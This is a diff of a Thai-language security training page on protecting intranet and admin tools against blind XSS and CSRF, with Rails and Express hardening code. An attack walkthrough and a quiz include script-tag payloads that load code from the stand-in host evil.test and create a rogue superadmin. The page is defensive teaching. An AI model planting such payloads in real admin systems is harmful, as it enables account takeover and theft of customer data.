@@ -36,7 +36,7 @@
 <link rel="apple-touch-icon" href="../apple-touch-icon.png">
 <link rel="manifest" href="../site.webmanifest">
 <meta name="theme-color" content="#f6f5f1">
-<link rel="stylesheet" href="../assets/site.css?v=9e0b4112e4">
+<link rel="stylesheet" href="../assets/site.css?v=87ace4bf5b">
 <script src="../assets/consent.js?v=037bb4728c"></script>
 </head>
 <body data-slug="18-intranet-and-admin">
@@ -81,42 +81,53 @@
 <a href="22-additional-resources.html" title="แหล่งข้อมูลเพิ่มเติม">22·แหล่งข้อมูล</a>
 <span class="grp">| แบบสอบถาม:</span>
 <a href="q1-developer-survey.html" title="แบบสำรวจความปลอดภัยสำหรับนักพัฒนา">Q1·dev</a>
-<a href="q2-awareness-survey.html" title="แบบสำรวจความตระหนักรู้ภัยไซเบอร์">Q2·ทุกคน</a></nav></header>
+<a href="q2-awareness-survey.html" title="แบบสำรวจความตระหนักรู้ภัยไซเบอร์">Q2·ทุกคน</a></nav>
+<div class="topnav"><a class="tn-prev" href="17-dependencies-and-cves.html" title="17 Dependency และ CVE"><i>◀</i><span>17 Dependency และ CVE</span></a><a class="tn-next" href="19-misconfiguration-and-errors.html" title="19 การตั้งค่าผิดพลาดและการจัดการ error"><span>19 การตั้งค่าผิดพลาดและการจัดการ error</span><i>▶</i></a></div>
+
+</header>
   <main>
 <div class="col">
 <p class="prompt">guest@websec ~ % <b>man 18-intranet-and-admin</b></p>
 <h1>18 · ความปลอดภัยของ intranet และระบบ admin</h1>
-<p class="lede">เครื่องมือ admin มีอำนาจมากที่สุด สร้างเร็วที่สุด และถูกตรวจน้อยที่สุด ผู้โจมตีรู้ดี ยึด admin ได้คนเดียวก็ได้ผู้ใช้ทุกคน</p>
-<div class="tldr">หน้า Admin คือเป้าหมายหลักของผู้โจมตี ต้องแยกไว้คนละ subdomain หลัง VPN และ MFA ทำการ escape ข้อมูลจากผู้ใช้ทุกจุดที่นำมาแสดง ยืนยันตัวตนซ้ำก่อนทำคำสั่งสำคัญ และบันทึก Audit Log ทุกการกระทำ</div>
+<p class="lede">เครื่องมือ admin มีอำนาจมากที่สุด สร้างเร็วที่สุด และถูกตรวจน้อยที่สุด — ยึด admin ได้คนเดียวก็ได้ผู้ใช้ทุกคน</p>
+<div class="tldr">แยก admin ไว้คนละ subdomain หลัง VPN + MFA, escape ข้อมูลผู้ใช้ทุกจุด, ยืนยันตัวตนซ้ำก่อนทำคำสั่งเสี่ยง และเก็บ Audit Log ทุกการเปลี่ยนแปลง</div>
 <h2 class="h-danger">ทำไมระบบ admin จึงพิเศษ</h2>
-<p>หน้า admin ทำได้ทุกอย่าง และแสดงสิ่งที่คนทั่วไปพิมพ์เข้ามา: ticket โปรไฟล์ ชื่อไฟล์ เหมาะกับ XSS มาก</p>
-<p>"ระบบภายใน" ไม่ใช่กำแพง เบราว์เซอร์ของพนักงานก็ใช้อ่านอีเมลและท่องเว็บด้วย</p>
-<h2 class="h-danger">18.1 Cross-site scripting ในเครื่องมือ admin</h2>
-<p>ฟิลด์ที่ไม่ได้ escape ช่องเดียวในหน้า admin ก็พอ สคริปต์รันในนาม admin และแอบสร้าง admin ใหม่ได้</p>
-<div class="anim" data-actors="Attacker|Public site|Admin app|Support agent" data-title="จาก ticket ซัพพอร์ต สู่การยึดระบบทั้งหมด"><script type="application/json">[{"f": 0, "t": 1, "l": "ticket subject: Refund <script src=//evil.test/a.js>", "k": "a", "c": "เว็บสาธารณะ escape อย่างถูกต้อง จึงไม่มีอะไรเกิดขึ้นที่นั่น"}, {"f": 3, "t": 2, "l": "GET /admin/tickets", "c": "พนักงานซัพพอร์ตเปิดคิว ticket ในเครื่องมือ admin ภายใน"}, {"f": 2, "t": 3, "l": "<td><%= raw ticket.subject %><\/td>", "k": "a", "c": "view ของ admin ถูกสร้างอย่างเร่งรีบ และแสดงหัวเรื่องโดยไม่ escape"}, {"n": 3, "l": "a.js runs with the agent's session", "k": "a", "c": "สคริปต์รันบน <code>admin.example.com<\/code> และอ่าน CSRF token จากหน้าได้ token จึงไม่ช่วย"}, {"f": 3, "t": 2, "l": "POST /admin/users {role: superadmin, email: backup@evil.test}", "k": "a", "c": "มันสร้าง superadmin คนใหม่อย่างเงียบๆ"}, {"f": 0, "t": 2, "l": "log in as backup@evil.test → export all customers", "k": "a", "c": "<b>ระบบถูกยึดทั้งหมด<\/b> audit log ชี้ว่าเป็นความผิดของพนักงานซัพพอร์ต"}, {"n": 2, "l": "escaped views + CSP + re-auth for role changes + alert on new admins", "k": "k", "c": "ข้อใดข้อหนึ่งก็ตัดห่วงโซ่นี้ได้ การ escape คือทางแก้จริง ที่เหลือช่วยจำกัดความเสียหาย"}]</script></div>
-<p>ทางแก้เดียวกับหัวข้อ 04 แต่ต้องใช้กับเครื่องมือภายใน <b>เข้มงวดเท่ากัน</b></p>
-<h2 class="h-danger">18.2 CSRF ต่อผู้ดูแลระบบ</h2>
-<p>CSRF ต่อ admin ทำได้ทุกอย่างที่ admin ทำได้ ตัวอย่างจริง: หน้าเว็บที่แอบเปลี่ยนการตั้งค่าเราเตอร์ที่บ้านของคนอื่น</p>
-<p>ป้องกันแบบเดียวกับหัวข้อ 07 อย่าปิด CSRF "เพราะเป็นของภายใน"</p>
-<h2 class="h-fix">18.3 ข้อควรระวังเพิ่มเติม</h2>
-<p>วางแผนสำหรับวันที่บัญชี admin ถูกยึด:</p>
+<p>หน้า admin แสดงข้อมูลจากคนนอก (ticket, โปรไฟล์, ชื่อไฟล์) ด้วยสิทธิ์สูงสุด คำว่า "ระบบภายใน" ไม่ใช่กำแพง เพราะเบราว์เซอร์พนักงานก็เปิดอีเมลและท่องเว็บด้วย</p>
+<div class="ig ig-flow">
+<div class="ig-s c"><span class="ig-i">🛡️</span><b>VPN / IP Gate</b><small>เฉพาะวงออฟฟิศหรือ VPN</small></div>
+<div class="ig-s p"><span class="ig-i">🌐</span><b>แยก Subdomain</b><small>admin.example.com</small></div>
+<div class="ig-s g"><span class="ig-i">🔑</span><b>Admin + MFA</b><small>passkey / security key</small></div>
+<div class="ig-s y"><span class="ig-i">⏱️</span><b>Role + Re-auth</b><small>ยืนยันซ้ำก่อนคำสั่งเสี่ยง</small></div>
+<div class="ig-s g"><span class="ig-i">📜</span><b>Audit + Alert</b><small>บันทึกทุกการเปลี่ยนแปลง</small></div>
+</div>
+<h2 class="h-danger">18.1 XSS และ 18.2 CSRF ในระบบ admin</h2>
+<p>ฟิลด์ที่ไม่ escape ช่องเดียว (Blind XSS) หรือการปิด CSRF ทำให้ผู้โจมตีสั่งงานในนาม admin และแอบสร้าง superadmin ใหม่ได้</p>
+<div class="anim" data-actors="Attacker|Public site|Admin app|Support agent" data-title="จาก ticket ซัพพอร์ต สู่การยึดระบบทั้งหมด"><script type="application/json">[{"f": 0, "t": 1, "l": "ticket subject: Refund <script src=//evil.test/a.js>", "k": "a", "c": "เว็บสาธารณะ escape ไว้ดี จึงไม่เกิดอะไรขึ้น"}, {"f": 3, "t": 2, "l": "GET /admin/tickets", "c": "พนักงานซัพพอร์ตเปิดคิว ticket ใน admin"}, {"f": 2, "t": 3, "l": "<td><%= raw ticket.subject %><\/td>", "k": "a", "c": "view ของ admin แสดงหัวเรื่องโดยไม่ escape"}, {"n": 3, "l": "a.js runs with agent's session", "k": "a", "c": "รันบน <code>admin.example.com<\/code> อ่าน CSRF token ได้"}, {"f": 3, "t": 2, "l": "POST /admin/users {role: superadmin, email: backup@evil.test}", "k": "a", "c": "แอบสร้าง superadmin ใหม่อย่างเงียบๆ"}, {"f": 0, "t": 2, "l": "log in as backup@evil.test → export all customers", "k": "a", "c": "<b>ยึดระบบสำเร็จ<\/b> Audit log ชี้ไปที่พนักงานซัพพอร์ต"}, {"n": 2, "l": "escaped views + CSP + re-auth + new-admin alert", "k": "k", "c": "การ escape ตัดวงจรได้ ที่เหลือช่วยจำกัดความเสียหาย"}]</script></div>
+<div class="code" data-label="Escape output และห้ามปิด CSRF ใน admin">
+<pre data-lang="rails"><span class="ok">&lt;td&gt;&lt;%= ticket.subject %&gt;&lt;/td&gt;</span>                     <span class="c"># escape อัตโนมัติ</span>
+<span class="bad">&lt;td&gt;&lt;%= raw ticket.subject %&gt;&lt;/td&gt;</span>                 <span class="c"># blind XSS ในหน้า admin</span>
+
+class Admin::BaseController &lt; ApplicationController
+  <span class="bad"># ห้ามทำ: skip_forgery_protection</span>
+end</pre>
+<pre data-lang="node"><span class="ok">&lt;td&gt;&lt;%= ticket.subject %&gt;&lt;/td&gt;</span>                     <span class="c">// EJS: escape แล้ว</span>
+<span class="bad">&lt;td&gt;&lt;%- ticket.subject %&gt;&lt;/td&gt;</span>                     <span class="c">// EJS: raw HTML (blind XSS)</span></pre>
+</div>
+<h2 class="h-fix">18.3 ป้องกันหลายชั้นสำหรับระบบ admin</h2>
+<p>ออกแบบเผื่อวันที่ session ของ admin ถูกขโมย เพื่อจำกัดวงความเสียหาย:</p>
 <div class="demo"><header><b>sim: เสริมความแข็งแรงให้ระบบ admin</b><span>ผู้โจมตีได้ session ของพนักงานซัพพอร์ต จะไปได้ไกลแค่ไหน?</span></header><div class="body">
 <div class="grid2">
 <div id="ad-opts" style="display:grid;gap:6px"></div>
 <div><p class="cap">ขอบเขตความเสียหาย</p><div class="meter"><span id="ad-bar"></span></div><div class="out" id="ad-out" style="margin-top:10px"></div></div>
 </div>
 </div></div>
-<ul>
-<li><b>บทบาท</b> ซัพพอร์ตไม่ต้องมีสิทธิ์ของการเงิน ตรวจที่เซิร์ฟเวอร์ทุกครั้ง</li>
-<li><b>แยกบัญชี admin</b> ใช้ passkey หรือ security key</li>
-<li><b>ถามยืนยันอีกครั้ง</b> ก่อนทำสิ่งอันตราย เช่น export หรือเปลี่ยนสิทธิ์</li>
-<li><b>ใช้ได้เฉพาะผ่าน VPN หรือเครือข่ายออฟฟิศ</b></li>
-<li><b>แยก subdomain</b> เช่น <code>admin.example.com</code> XSS บนเว็บสาธารณะจะเอื้อมไม่ถึงคุกกี้ admin</li>
-<li><b>Audit log + การแจ้งเตือน</b> ทุกการกระทำที่ใช้สิทธิ์สูง</li>
-</ul>
-<div class="rp no">ไม่มีอะไรในตัว gem admin escape ให้ แต่บทบาท จำกัด IP ยืนยันซ้ำ และ audit log เป็นของเรา (ลอง <code>pundit</code> กับ <code>audited</code>)</div>
-<div class="code">
-<pre data-lang="rails"><span class="c"># config/routes.rb: admin only on its own host</span>
+<div class="ig ig-vs">
+<div class="bad"><b>✗ ห้ามทำ</b><ul><li>วาง admin ไว้ที่ <code>example.com/admin</code></li><li>แชร์คุกกี้หรือบัญชีล็อกอินกับผู้ใช้ทั่วไป</li><li>ปิด CSRF "เพราะเป็นระบบภายใน"</li><li>ให้สิทธิ์ superadmin กับพนักงานทุกคน</li></ul></div>
+<div class="ok"><b>✓ ควรทำ</b><ul><li>แยกไป <code>admin.example.com</code> (host-only cookie)</li><li>บังคับ VPN + บัญชี admin แยก + passkey/MFA</li><li>ตรวจ role ฝั่งเซิร์ฟเวอร์ + ยืนยันซ้ำทุก 5 นาที</li><li>บันทึก Audit Log และแจ้งเตือนเมื่อเปลี่ยนสิทธิ์/export</li></ul></div>
+</div>
+<div class="rp no">gem admin escape ให้ แต่ role, จำกัด IP, ยืนยันซ้ำ และ audit log ต้องทำเอง (ลอง <code>pundit</code> + <code>audited</code>)</div>
+<div class="code" data-label="ล็อกระบบ admin เป็นชั้นๆ (Rails / Express)">
+<pre data-lang="rails"><span class="c"># config/routes.rb: admin ใช้ได้เฉพาะโฮสต์ของตัวเอง</span>
 constraints(host: "admin.example.com") do
   namespace :admin do
     resources :users
@@ -124,14 +135,14 @@ constraints(host: "admin.example.com") do
 end
 
 class Admin::BaseController &lt; ApplicationController
-  ADMIN_NET = IPAddr.new("10.0.0.0/8")             <span class="c"># VPN range (trust your proxy config)</span>
+  ADMIN_NET = IPAddr.new("10.0.0.0/8")             <span class="c"># วง VPN (ตั้งค่า trusted proxy ให้ถูก)</span>
   before_action { head :forbidden unless ADMIN_NET.include?(request.remote_ip) }
-  before_action :require_admin_session!            <span class="c"># separate admin login + MFA</span>
+  before_action :require_admin_session!            <span class="c"># บัญชี admin แยก + MFA</span>
   content_security_policy { |p| p.default_src :self; p.script_src :self }
 end
 
 class Admin::RolesController &lt; Admin::BaseController
-  before_action -&gt; { require_recent_auth!(5.minutes) }   <span class="c"># your helper: re-prompt</span>
+  before_action -&gt; { require_recent_auth!(5.minutes) } <span class="c"># ยืนยันตัวตนซ้ำ</span>
   def update
     user = User.find(params[:user_id])
     authorize user, :change_role?                  <span class="c"># Pundit policy</span>
@@ -139,10 +150,10 @@ class Admin::RolesController &lt; Admin::BaseController
     AuditLog.create!(actor: Current.admin, action: "role_change", target: user)
   end
 end</pre>
-<pre data-lang="node"><span class="c">// Express: lock the admin router down in layers</span>
+<pre data-lang="node"><span class="c">// Express: ล็อก admin router เป็นชั้นๆ</span>
 const admin = express.Router();
-admin.use(requireNetwork(["10.0.0.0/8"]));          <span class="c">// VPN range (behind a trusted proxy)</span>
-admin.use(requireAdminSession);                       <span class="c">// separate admin login + MFA</span>
+admin.use(requireNetwork(["10.0.0.0/8"]));          <span class="c">// วง VPN (หลัง trusted proxy)</span>
+admin.use(requireAdminSession);                     <span class="c">// บัญชี admin แยก + MFA</span>
 admin.use(helmet.contentSecurityPolicy({ directives: { defaultSrc: ["'self'"] } }));
 
 admin.post("/users/:id/role", requireRole("superadmin"), requireRecentAuth(5 * 60),
@@ -150,8 +161,9 @@ admin.post("/users/:id/role", requireRole("superadmin"), requireRecentAuth(5 * 6
     await audit.log(req.admin.id, "role_change", req.params.id, req.body.role);
     …
   });
-app.use(vhost("admin.example.com", admin));            <span class="c">// separate host</span></pre>
+app.use(vhost("admin.example.com", admin));         <span class="c">// แยกโฮสต์</span></pre>
 </div>
+<div class="term" data-title="ทดสอบการแยก admin จากนอกวง VPN" data-prompt="~ %"><script type="application/json">[{"c":"curl -i https://admin.example.com/admin/users","o":"HTTP/2 403 Forbidden","n":"ถูกบล็อกตั้งแต่ชั้น VPN/IP ก่อนถึงหน้าล็อกอิน"},{"c":"curl -i https://example.com/admin/users","o":"HTTP/2 404 Not Found","n":"Host constraint กันไม่ให้เข้า route admin บนโดเมนหลัก"}]</script></div>
 
 <h2 class="h-try" id="check">ลองเช็กความเข้าใจ</h2>
 <div class="quiz" data-a="2"><p>ลูกค้ากรอกชื่อบริษัทเป็น <code>&lt;script src="https://evil.test/x.js"&gt;&lt;/script&gt;</code> หน้าเว็บสาธารณะ escape ไว้ดีจึงไม่เกิดอะไรขึ้น แต่สคริปต์นี้ยังยึดระบบเราได้อย่างไร?</p><div class="opts"><button type="button">มันไปรันเองในไฟล์ backup ของ PostgreSQL</button><button type="button">มันทำให้ใบรับรอง TLS พัง</button><button type="button">หน้าจอ Admin ภายในเขียนลวกๆ ด้วย <code>&lt;%= raw company.name %&gt;</code> ทันทีที่แอดมินเปิดดูรายการ สคริปต์ก็รันด้วยสิทธิ์แอดมินทันที (Blind XSS)</button><button type="button">มันทะลุผ่าน VPN เข้ามาเองได้</button></div><p class="explain">เครื่องมือภายในต้องแสดงข้อมูลดิบที่คนนอกกรอกเข้ามา พร้อมถือสิทธิ์สูงสุด จึงต้อง escape และใส่ CSP เข้มงวดไม่แพ้เว็บหน้าบ้าน</p></div>
@@ -162,7 +174,7 @@ app.use(vhost("admin.example.com", admin));            <span class="c">// separa
   </main>
   <footer class="site">อ้างอิงจาก <a href="https://guides.rubyonrails.org/security.html">Ruby on Rails Security Guide</a> (CC BY-SA 4.0), <a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>, <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a> และ <a href="https://infosec.mozilla.org/guidelines/web_security.html">Mozilla Web Security Guidelines</a> เขียนสำหรับทีมพัฒนาของเรา ตัวอย่างโค้ดเพื่อการอธิบาย ข้อความในผลการจำลองบางส่วนยังเป็นภาษาอังกฤษ</footer>
 </div>
-<script src="../assets/site.js?v=3679aafbd8"></script>
+<script src="../assets/site.js?v=c2576142b5"></script>
 <script src="../assets/pages/18-intranet-and-admin.js?v=6ed6f56b7a"></script>
 </body>
 </html>
